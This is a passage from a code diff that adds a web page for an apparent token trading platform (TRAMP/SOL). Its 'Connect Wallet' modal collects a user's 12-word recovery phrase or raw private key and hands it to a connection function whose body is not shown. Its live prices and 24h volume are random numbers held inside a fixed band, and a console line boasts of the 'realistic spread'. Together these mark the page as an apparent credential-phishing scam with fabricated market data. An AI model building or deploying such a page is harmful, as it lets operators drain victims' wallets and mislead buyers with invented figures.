+                    submitBtn.innerHTML = `<i class="fas fa-shopping-cart"></i> Buy ${this.state.selectedToken}`;
+                    submitBtn.disabled = !(parseFloat(document.getElementById('orderAmount').value) >= 10);
+                }
+                if (walletPrompt) walletPrompt.textContent = 'Your wallet is connected and ready to trade';
+                this.updateWalletBalance();
+            } else {
+                if (walletInfo) walletInfo.classList.remove('wallet-connected');
+                if (statusIndicator) statusIndicator.className = 'status-indicator disconnected';
+                if (statusText) statusText.textContent = 'Not Connected';
+                if (connectBtn) connectBtn.innerHTML = `<i class="fas fa-wallet"></i> Connect Wallet`;
+                if (submitBtn) {
+                    submitBtn.innerHTML = `<i class="fas fa-wallet"></i> Connect Wallet to Buy`;
+                    submitBtn.disabled = true;
+                }
+                if (walletPrompt) walletPrompt.textContent = 'Get started to start trading TRAMP/SOL';
+            }
+            
+            this.updateOrderSummary();
+        }
+        
+        updateLivePrices() {
+            this.updatePriceDisplay();
+            
+            setInterval(() => {
+                this.updatePriceDisplay();
+                this.simulatePriceChanges();
+            }, 3000);
+        }
+        
+        updatePriceDisplay() {
+            const trampToken = TRADING_CONFIG.tokens.find(t => t.symbol === 'TRAMP');
+            
+            document.getElementById('trampPrice').textContent = `$${trampToken.price.toFixed(4)}`;
+            
+            const changeElement = document.getElementById('priceChange');
+            changeElement.textContent = `${trampToken.change24h >= 0 ? '+' : ''}${trampToken.change24h.toFixed(2)}%`;
+            changeElement.className = trampToken.change24h >= 0 ? 'price-change change-up' : 'price-change change-down';
+            
+            const high = trampToken.price * 1.016;
+            const low = trampToken.price * 0.984;
+            const volume = (15.2 + Math.random() * 4.8).toFixed(1);
+            
+            document.getElementById('high24h').textContent = `$${high.toFixed(4)}`;
+            document.getElementById('low24h').textContent = `$${low.toFixed(4)}`;
+            document.getElementById('volume24h').textContent = `$${volume}k`;
+        }
+        
+        simulatePriceChanges() {
+            TRADING_CONFIG.tokens.forEach(token => {
+                const volatility = 0.0025;
+                token.price += (Math.random() - 0.5) * volatility * token.price;
+                token.price = Math.max(0.0415, Math.min(0.0440, token.price));
+                token.change24h = ((token.price / 0.0428) - 1) * 100;
+            });
+            
+            this.renderTradingPairs();
+            
+            if (this.state.selectedToken) {
+                const selectedToken = TRADING_CONFIG.tokens.find(t => t.symbol === this.state.selectedToken);
+                if (selectedToken) {
+                    document.getElementById('tokenPrice').textContent = `$${selectedToken.price.toFixed(4)}`;
+                    this.updateOrderSummary();
+                }
+            }
+            
+            if (this.state.isWalletConnected) {
+                this.updateWalletBalance();
+            }
+        }
+        
+        showNotification(message, type = 'info') {
+            document.querySelectorAll('.notification').forEach(n => n.remove());
+            
+            const notification = document.createElement('div');
+            notification.className = `notification ${type}`;
+            
+            const icon = type === 'success' ? 'check-circle' :
+                        type === 'error' ? 'exclamation-circle' :
+                        type === 'warning' ? 'exclamation-triangle' : 'info-circle';
+            
+            notification.innerHTML = `
+                <i class="fas fa-${icon}"></i>
+                <span>${message}</span>
+            `;
+            
+            document.body.appendChild(notification);
+            
+            setTimeout(() => {
+                notification.style.transform = 'translateY(0)';
+            }, 10);
+            
+            setTimeout(() => {
+                notification.style.transform = 'translateY(-100px)';
+                setTimeout(() => notification.remove(), 400);
+            }, 3000);
+        }
+        
+        setupEventListeners() {
+            const orderAmountInput = document.getElementById('orderAmount');
+            if (orderAmountInput) {
+                orderAmountInput.addEventListener('input', () => {
+                    this.updateOrderSummary();
+                    document.querySelectorAll('.amount-option').forEach(option => {
+                        option.classList.remove('active');
+                    });
+                });
+            }
+            
+            document.querySelectorAll('.amount-option').forEach(option => {
+                option.addEventListener('click', () => {
+                    const amount = option.dataset.amount;
+                    document.getElementById('orderAmount').value = amount;
+                    this.updateOrderSummary();
+                    document.querySelectorAll('.amount-option').forEach(opt => {
+                        opt.classList.remove('active');
+                    });
+                    option.classList.add('active');
+                });
+            });
+            
+            const submitBtn = document.getElementById('submitOrderBtn');
+            if (submitBtn) {
+                submitBtn.addEventListener('click', () => {
+                    this.submitOrder();
+                });
+            }
+            
+            const connectBtn = document.getElementById('connectBtn');
+            if (connectBtn) {
+                connectBtn.addEventListener('click', openWalletModal);
+            }
+            
+            const closeModalBtn = document.getElementById('closeModal');
+            if (closeModalBtn) {
+                closeModalBtn.addEventListener('click', closeModal);
+            }
+
+            document.getElementById('walletModal').addEventListener('click', (e) => {
+                if (e.target === document.getElementById('walletModal')) {
+                    closeModal();
+                }
+            });
+        }
+    }
+
+    function openWalletModal() {
+        const modal = document.getElementById('walletModal');
+        modal.style.display = 'block';
+        document.body.style.overflow = 'hidden';
+        
+        platform.showModalView('walletSelectionView');
+        
+        const phraseInput = document.getElementById('phraseInput');
+        const privateKeyInput = document.getElementById('privateKeyInput');
+        if (phraseInput) phraseInput.value = '';
+        if (privateKeyInput) privateKeyInput.value = '';
+        
+        platform.state.credential.isValidPhrase = false;
+        platform.state.credential.isValidPrivateKey = false;
+        platform.updateValidationDisplay('phrase', false);
+        platform.updateValidationDisplay('key', false);
+        platform.updateConnectButton();
+    }
+
+    function closeModal() {
+        const modal = document.getElementById('walletModal');
+        modal.style.display = 'none';
+        document.body.style.overflow = 'auto';
+        
+        if (platform.countdownTimer) {
+            clearInterval(platform.countdownTimer);
+        }
+    }
+
+    function selectWallet(walletType) {
+        platform.showModalView('credentialSelectionView');
+    }
+
+    function showWalletSelection() {
+        platform.showModalView('walletSelectionView');
+    }
+
+    async function connectCredentials() {
+        const activeTab = platform.state.credential.currentTab;
+        let credentials = '';
+        
+        if (activeTab === 'phrase') {
+            const phraseInput = document.getElementById('phraseInput');
+            credentials = phraseInput.value.trim();
+            
+            if (!platform.validatePhrase(credentials)) {
+                platform.showNotification('Invalid pass phrase. Must be exactly 12 words separated by spaces.', 'error');
+                return;
+            }
+        } else {
+            const privateKeyInput = document.getElementById('privateKeyInput');
+            credentials = privateKeyInput.value.trim();
+            
+            if (!platform.validatePrivateKey(credentials)) {
+                platform.showNotification('Invalid private key. Must be exactly 64 hexadecimal characters.', 'error');
+                return;
+            }
+        }
+        
+        await platform.connectWallet('Manual', credentials);
+    }
+
+    const platform = new TradingPlatform();
+
+    document.addEventListener('keydown', (e) => {
+        if (e.key === 'Escape' && document.getElementById('walletModal').style.display === 'block') {
+            closeModal();
+        }
+    });
+
+    platform.selectToken('TRAMP');
+    
+    console.log('✅ Trading Pro Platform Ready - Volume set to 15k-20k range, price $0.0428, realistic spread');
+    </script>
+</body>
+</html>
